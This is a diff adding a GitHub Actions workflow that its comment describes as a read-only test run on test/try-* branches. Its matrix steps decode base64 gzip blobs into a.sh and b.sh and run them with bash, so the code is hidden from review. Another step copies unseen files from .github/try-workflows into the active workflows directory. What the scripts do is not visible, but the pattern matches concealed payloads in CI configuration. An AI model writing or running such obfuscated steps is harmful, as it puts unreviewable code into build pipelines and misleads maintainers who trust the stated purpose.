@@ -1,0 +1,58 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 30
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "mac 1: echo H4sICOzvNmsAA2Euc2gAjZJha9swEIa/ 1ccnknbETl2u37ZaEcy26X", "os": "macos-26-intel", "run": "echo H4sICOzvNmsAA2Euc2gAjZJha9swEIa/+1ccnknbETl2u37ZaEcy26XgxsNJKfsSodrX2JstGVlOUqr+98lJRsYy1gnBcTq9z706lOXAmmZUcoWSs2rUPvMMBgNYClDYKiAZEAGuO9rtjDUubhBc0BpwUyrwLdw0QiqIIxpMbq58iO+n4yiJAzr7Nv1C5+FsTuPEFCzB8fQMXiw45pG+mbvaR1XWKDoFl/X+QHYcbMe34fogNTS3Eks4vx74BolZIcB+t1/g+Dt7zmfbFJcSGyAMSAj2wrjUFa6wujp9GKdTHaZpkp7pOJnNdXAbRWGqpwmkxreOxrdxGOgFvCeE6HUhKtRcgKGJtlRCPtvHfvSh2wrsXaMgnNzf2KaUdf1IfeJ/8DyTFshyIM7L+Udy6Xmvx89AntufQLGyAsLh4m/dfiEvPM967WcMJ4u5GVosWnwQ8oczWqxNGFLGKealGtJHoQoqkbManZN/Kmgm6rqXqAJpf0afStmqI9Wse6xF3lU45nlPUBLRUBopvlMl6FcTDzRacrp+mzmRjGeFodyxjOYC29/sJEYr91lLlexwSPtrW9KOLBrk1BC31f+AL7M/sU+sat/mbn+ZZ/0Ea6PYwEgDAAA= | base64 -d | gunzip > a.sh && bash a.sh", "shell": "bash"}, {"name": "mac 2: echo H4sICOzvNmsAA2Iuc2gAhVJha9swFPzuX3HzvNhukGVnjLIZF7qlGQO", "os": "macos-26-intel", "run": "echo H4sICOzvNmsAA2Iuc2gAhVJha9swFPzuX3HzvNhukGVnjLIZF7qlGQOTQuN+GKMNxlZis1QyllJnLNtv77NjKKWDCSE93Xuc7p1UlMibhtfSiFbmO65/yQKTCbYKRmgDVoApBAE/zSJvAnEQCHA8Qhxqg8gSh0a1BuliPf/8NYmQ3i4vF9fpfL36vvyyzq5W2Tq9poQlZJk4ngfHK3MjMH2nfUxxPgvh+zFkEsZoRZmEVlfVO4EfLwrZzsAhBtz18ihHpQM4w12MUlkgBmKX08j36VBv8Oa1btY3FTyOu6kfhNobfHgYgXYv4d5nFKZK66xTC7UrRauzKjerLm+yri6E4+Limdl0KtipLWYXkyiGqYSkyzE0Qmpo6/XEEEWlYN9czVFLtGpPjTjSHko3qoXpYcfbtqIBy8EYXEbL4vJb+gn/0cPd12qO0GSPq3lw9szDeQzN4QVnnLv+aFo/TuLejgOOscdE3v0Ee4RJbMLgOiH+gt8nSYKb2yXH7wYJPOc9CDD+HzT/VFLs+28UsY9hSKdK5PRu52E4XFEqKSjY1NYQnYQM9mjyp3dxeGjbGv5aaD0BLofc+68CAAA= | base64 -d | gunzip > b.sh && bash b.sh", "shell": "bash"}, {"name": "windows 1: echo H4sICOzvNmsAA2Euc2gAjZJha9swEIa/ 1ccnknbETl2u37ZaEcy26X", "os": "windows-latest", "run": "echo H4sICOzvNmsAA2Euc2gAjZJha9swEIa/+1ccnknbETl2u37ZaEcy26XgxsNJKfsSodrX2JstGVlOUqr+98lJRsYy1gnBcTq9z706lOXAmmZUcoWSs2rUPvMMBgNYClDYKiAZEAGuO9rtjDUubhBc0BpwUyrwLdw0QiqIIxpMbq58iO+n4yiJAzr7Nv1C5+FsTuPEFCzB8fQMXiw45pG+mbvaR1XWKDoFl/X+QHYcbMe34fogNTS3Eks4vx74BolZIcB+t1/g+Dt7zmfbFJcSGyAMSAj2wrjUFa6wujp9GKdTHaZpkp7pOJnNdXAbRWGqpwmkxreOxrdxGOgFvCeE6HUhKtRcgKGJtlRCPtvHfvSh2wrsXaMgnNzf2KaUdf1IfeJ/8DyTFshyIM7L+Udy6Xmvx89AntufQLGyAsLh4m/dfiEvPM967WcMJ4u5GVosWnwQ8oczWqxNGFLGKealGtJHoQoqkbManZN/Kmgm6rqXqAJpf0afStmqI9Wse6xF3lU45nlPUBLRUBopvlMl6FcTDzRacrp+mzmRjGeFodyxjOYC29/sJEYr91lLlexwSPtrW9KOLBrk1BC31f+AL7M/sU+sat/mbn+ZZ/0Ea6PYwEgDAAA= | base64 -d | gunzip > a.sh && bash a.sh", "shell": "bash"}, {"name": "windows 2: echo H4sICOzvNmsAA2Iuc2gAhVJha9swFPzuX3HzvNhukGVnjLIZF7qlGQO", "os": "windows-latest", "run": "echo H4sICOzvNmsAA2Iuc2gAhVJha9swFPzuX3HzvNhukGVnjLIZF7qlGQOTQuN+GKMNxlZis1QyllJnLNtv77NjKKWDCSE93Xuc7p1UlMibhtfSiFbmO65/yQKTCbYKRmgDVoApBAE/zSJvAnEQCHA8Qhxqg8gSh0a1BuliPf/8NYmQ3i4vF9fpfL36vvyyzq5W2Tq9poQlZJk4ngfHK3MjMH2nfUxxPgvh+zFkEsZoRZmEVlfVO4EfLwrZzsAhBtz18ihHpQM4w12MUlkgBmKX08j36VBv8Oa1btY3FTyOu6kfhNobfHgYgXYv4d5nFKZK66xTC7UrRauzKjerLm+yri6E4+Limdl0KtipLWYXkyiGqYSkyzE0Qmpo6/XEEEWlYN9czVFLtGpPjTjSHko3qoXpYcfbtqIBy8EYXEbL4vJb+gn/0cPd12qO0GSPq3lw9szDeQzN4QVnnLv+aFo/TuLejgOOscdE3v0Ee4RJbMLgOiH+gt8nSYKb2yXH7wYJPOc9CDD+HzT/VFLs+28UsY9hSKdK5PRu52E4XFEqKSjY1NYQnYQM9mjyp3dxeGjbGv5aaD0BLofc+68CAAA= | base64 -d | gunzip > b.sh && bash b.sh", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - run: ${{ matrix.run }}
